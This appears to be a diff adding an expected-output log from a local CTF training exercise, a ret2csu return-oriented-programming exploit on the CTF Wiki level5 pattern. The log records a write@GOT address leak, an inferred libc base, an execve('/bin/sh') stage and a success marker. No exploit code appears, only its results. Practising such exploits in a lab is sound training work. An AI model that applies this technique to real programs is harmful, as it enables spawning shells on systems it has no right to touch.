@@ -1,0 +1,7 @@
+Local training target: ret2csu / CTF Wiki medium ROP level5 pattern
+input> 
+[+] ret2csu write@GOT leak: 0x7fffff3013b0
+[+] inferred libc base: 0x7fffff20a000
+[+] execve('/bin/sh') stage: 0x7fffff2d67f0
+RET2CSU_EXECVE_OK
+target exit code: 0
